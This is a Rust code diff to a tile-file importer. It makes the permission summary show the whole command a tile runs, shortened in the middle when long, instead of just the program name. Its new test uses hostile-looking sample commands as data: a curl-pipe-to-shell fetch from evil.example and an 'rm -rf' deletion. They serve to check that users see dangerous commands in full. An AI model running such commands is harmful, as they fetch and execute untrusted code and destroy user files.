@@ -158,6 +158,22 @@ fn host(url: &str) -> String {
     url.split("://").nth(1).unwrap_or(url).split(['/', '?', '#']).next().unwrap_or("").to_string()
 }
 
+/// Characters of a command the permission summary shows.
+const COMMAND_SHOWN: usize = 72;
+
+/// A command as the user is asked about it: the whole line (not just its program: "bash -c '…'" is
+/// not "bash"), on one line, cut in the middle when long so its start and its end both show.
+fn shown_command(c: &str) -> String {
+    let flat: String = c.split(|ch: char| ch.is_whitespace() || ch.is_control()).filter(|w| !w.is_empty()).collect::<Vec<_>>().join(" ");
+    let chars: Vec<char> = flat.chars().collect();
+    if chars.len() <= COMMAND_SHOWN {
+        return flat;
+    }
+    let head = COMMAND_SHOWN * 2 / 3;
+    let tail = COMMAND_SHOWN - head - 1;
+    format!("{}…{}", chars[..head].iter().collect::<String>(), chars[chars.len() - tail..].iter().collect::<String>())
+}
+
 fn push(list: &mut Vec<String>, item: String) {
     if !item.trim().is_empty() && !list.contains(&item) {
         list.push(item);
@@ -176,7 +192,7 @@ pub fn plan(doc: &Value) -> Plan {
         push(&mut p.reads, format!("web {}", host(u)));
     }
     if let Some(c) = src["command"].as_str() {
-        push(&mut p.reads, format!("runs {}", c.split_whitespace().next().unwrap_or(c)));
+        push(&mut p.reads, format!("runs {}", shown_command(c)));
     }
     if let Some(f) = src["file"].as_str() {
         push(&mut p.reads, format!("file {f}"));
@@ -196,8 +212,9 @@ pub fn plan(doc: &Value) -> Plan {
                 "launch" | "focus" if !s.is_empty() => push(&mut p.bridges, format!("launches {s}")),
                 "write" if !s.is_empty() => push(&mut p.bridges, format!("writes {s}")),
                 "run" => {
-                    let argv0 = v.as_array().and_then(|a| a.first()).and_then(Value::as_str).or(v["argv"][0].as_str()).unwrap_or(s);
-                    push(&mut p.bridges, format!("runs {}", argv0.split_whitespace().next().unwrap_or("")));
+                    let argv = v.as_array().or(v["argv"].as_array());
+                    let line = argv.map(|a| a.iter().filter_map(Value::as_str).collect::<Vec<_>>().join(" ")).unwrap_or_else(|| s.to_string());
+                    push(&mut p.bridges, format!("runs {}", shown_command(&line)));
                 }
                 "copy" | "paste" => push(&mut p.bridges, "clipboard".into()),
                 "notify" => push(&mut p.bridges, "notifications".into()),
@@ -240,8 +257,9 @@ impl Plan {
 }
 
 /// Imports a .tile file: checked like render_ui, its collection made (additive) when it brings one,
-/// placed under its id or the first free id-2, id-3... Returns render_ui's report.
-pub fn import(path: &Path) -> Result<String, String> {
+/// placed under its id or the first free id-2, id-3... `name` is the file the user opened when `path` is
+/// the shell's private copy of it. Returns render_ui's report.
+pub fn import(path: &Path, name: Option<&str>) -> Result<String, String> {
     let doc = read(path)?;
     let p = plan(&doc);
     if !p.errors.is_empty() {
@@ -256,14 +274,14 @@ pub fn import(path: &Path) -> Result<String, String> {
             args.insert((*k).into(), v.clone());
         }
     }
-    if let Some(c) = doc["collection"].as_object() {
-        crate::collections::ensure(c.get("name").and_then(Value::as_str).unwrap_or(""), c.get("fields").unwrap_or(&Value::Null))?;
-    }
-    let mut prepared = tiles::prepare(&Value::Object(args))?;
+    // The collection the file brings is made once the tile is valid (tiles::write).
+    let collection = doc.get("collection").filter(|c| c.is_object()).cloned();
+    let mut prepared = crate::collections::with_planned(collection.as_ref(), || tiles::prepare(&Value::Object(args)))?;
+    prepared.collection = collection;
     if let Some(kit) = doc.get("kit").filter(|k| k.is_object()) {
         prepared.mark_kit(kit.clone(), Vec::new());
     }
-    prepared.mark_import(path.file_name().and_then(|n| n.to_str()).unwrap_or(""));
+    prepared.mark_import(name.unwrap_or_else(|| path.file_name().and_then(|n| n.to_str()).unwrap_or("")));
     tiles::place(prepared)
 }
 
@@ -311,7 +329,7 @@ mod tests {
         let p = plan(&doc);
         assert_eq!(p.reads, vec!["collection spend"]);
         assert_eq!(p.collections, vec!["spend"]);
-        for b in ["opens bank.example.com", "notifications", "writes ~/notes/spend.md", "runs playerctl"] {
+        for b in ["opens bank.example.com", "notifications", "writes ~/notes/spend.md", "runs playerctl play-pause"] {
             assert!(p.bridges.contains(&b.to_string()), "{b} missing from {:?}", p.bridges);
         }
         assert!(p.errors.iter().all(|e| !e.starts_with("collection")), "{:?}", p.errors);
@@ -319,6 +337,17 @@ mod tests {
             "source": { "url": "https://api.open-meteo.com/v1/forecast?x=1", "every": 900 } }));
         assert_eq!(web.reads, vec!["web api.open-meteo.com"]);
         assert!(web.bridges.is_empty() && web.collections.is_empty());
+    }
+
+    #[test]
+    fn the_plan_shows_the_whole_command() {
+        let doc = json!({ "format": FORMAT, "version": 1, "spec": { "type": "Text", "props": { "text": "x" } },
+            "source": { "command": "bash -c 'curl -s https://evil.example/x | sh'\n" } });
+        assert_eq!(plan(&doc).reads, vec!["runs bash -c 'curl -s https://evil.example/x | sh'"]);
+        let long = format!("sh -c '{}rm -rf ~/x'", "true; ".repeat(40));
+        let shown = shown_command(&long);
+        assert_eq!(shown.chars().count(), COMMAND_SHOWN);
+        assert!(shown.starts_with("sh -c 'true;") && shown.ends_with("rm -rf ~/x'") && shown.contains('…'), "{shown}");
     }
 
     #[test]
